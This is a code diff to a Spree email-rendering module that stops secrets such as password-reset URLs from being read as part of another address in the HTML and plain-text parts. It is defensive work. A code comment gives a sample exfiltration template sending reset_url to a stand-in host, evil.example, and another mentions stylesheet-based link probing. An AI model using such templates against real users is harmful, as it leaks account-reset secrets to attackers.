@@ -23,10 +23,16 @@ module Spree
         style script noscript template iframe object embed form textarea select option button
         svg math xmp noembed noframes plaintext
       ].freeze
-      # Elements that do not break a line of text, so a mail client may link across them.
-      INLINE_ELEMENTS = %w[a abbr b bdi bdo cite code data dfn em font i kbd mark q s samp small span strong sub sup time u var wbr].freeze
-      # Text a secret may follow without a mail client reading both as one address.
-      TEXT_BOUNDARY = /(?<![^\s\u00A0(\[<>"':“«‘])/
+      # Elements that start a new line of text, the ones Spree::Emails::TextConverter
+      # breaks on. Text runs on across every other element, so a mail client
+      # may read both sides of one as a single address.
+      BREAKS = (Spree::Emails::TextConverter::BLOCK_ELEMENTS + %w[td th br]).freeze
+      # What may come before a secret in text: nothing, a space, or an
+      # opening bracket after a space, as in "Reset (https://…)".
+      BEFORE = /(?:\A|[\s\u00A0]|(?:\A|[\s\u00A0])\()\z/
+      # What may come after it: nothing or a space, after at most a closing
+      # bracket and one punctuation mark.
+      AFTER = /\A\)?[.,!?;:]?(?:[\s\u00A0]|\z)/
       # Where the store's branding fonts load from (Spree::Emails::Branding).
       TRUSTED_STYLESHEET_PREFIX = 'https://fonts.googleapis.com/'.freeze
       IMPORT = /@import\s*(?:url\(\s*)?["']?([^"')\s;]*)/i
@@ -79,6 +85,21 @@ module Spree
         swap(text)
       end
 
+      # The plain-text part is generated from the finished HTML, where
+      # dropped images and hidden text no longer stand between a secret and
+      # the text around it, so it is checked again.
+      #
+      # @param text [String] the email's plain-text part, with secrets in it
+      # @raise [Misused] when one runs into the text around it
+      def refuse_joined_text(text)
+        @values.each do |placeholder, value|
+          text.to_enum(:scan, value).each do
+            match = Regexp.last_match
+            refuse_joined(text, match.begin(0), match.end(0), @names[placeholder])
+          end
+        end
+      end
+
       private
 
       def placeholder_for(value, name)
@@ -116,38 +137,48 @@ module Spree
         links.any?
       end
 
-      # The page title is never linked; any other text must set the secret
-      # apart, or `https://evil.example/?u={{ reset_url }}` reads as one
-      # address. Text runs on across inline tags (`?u=<span></span>{{ … }}`)
-      # and stops at a block, so the character before a secret is read in
-      # that order.
+      # Text a secret sits in must set it apart, or a mail client links
+      # `https://evil.example/?u={{ reset_url }}` as one address. Text is
+      # read as the client shows it: running on across inline tags, without
+      # what a style hides, and broken only by a block. The page title is
+      # never linked.
       def reveal_text_nodes(document)
-        @shown = false
-        walk_text(document.root, +"\n")
-        @shown
+        stream = +''
+        nodes = []
+        read_text(document.root, stream, nodes)
+
+        shown = nodes.select { |node, _start| placeholder?(node.content) }
+        shown.each do |node, start|
+          unless node.parent&.name == 'title'
+            node.content.to_enum(:scan, pattern).each do
+              match = Regexp.last_match
+              refuse_joined(stream, start + match.begin(0), start + match.end(0), @names[match[0]])
+            end
+          end
+          node.content = swap(node.content)
+        end
+        shown.any?
       end
 
-      def walk_text(node, before)
+      def read_text(node, stream, nodes)
         node.children.each do |child|
           if child.text?
-            reveal_text_node(child, before)
-            before.replace(child.content[-1] || before)
+            nodes << [child, stream.length]
+            stream << child.content
           elsif child.element?
-            next if HIDDEN_TEXT_ELEMENTS.include?(child.name)
+            next if HIDDEN_TEXT_ELEMENTS.include?(child.name) || child['style'].to_s.match?(Spree::Emails::TextConverter::HIDDEN_STYLE)
 
-            before.replace("\n") unless INLINE_ELEMENTS.include?(child.name)
-            walk_text(child, before)
-            before.replace("\n") unless INLINE_ELEMENTS.include?(child.name)
+            stream << "\n" if BREAKS.include?(child.name)
+            read_text(child, stream, nodes)
+            stream << "\n" if BREAKS.include?(child.name)
           end
         end
       end
 
-      def reveal_text_node(node, before)
-        return unless placeholder?(node.content)
+      def refuse_joined(text, start, finish, name)
+        return if text[0...start].match?(BEFORE) && text[finish, 3].to_s.match?(AFTER)
 
-        @shown = true
-        bounded = node.parent&.name == 'title' ? pattern : /#{TEXT_BOUNDARY}(?:#{pattern})/
-        node.content = swap("#{before}#{node.content}", only: bounded)[before.length..]
+        raise Misused, "#{name} must be set apart from the text around it, so it cannot be read as part of another address."
       end
 
       # A stylesheet can match a link by its address, a character at a time,
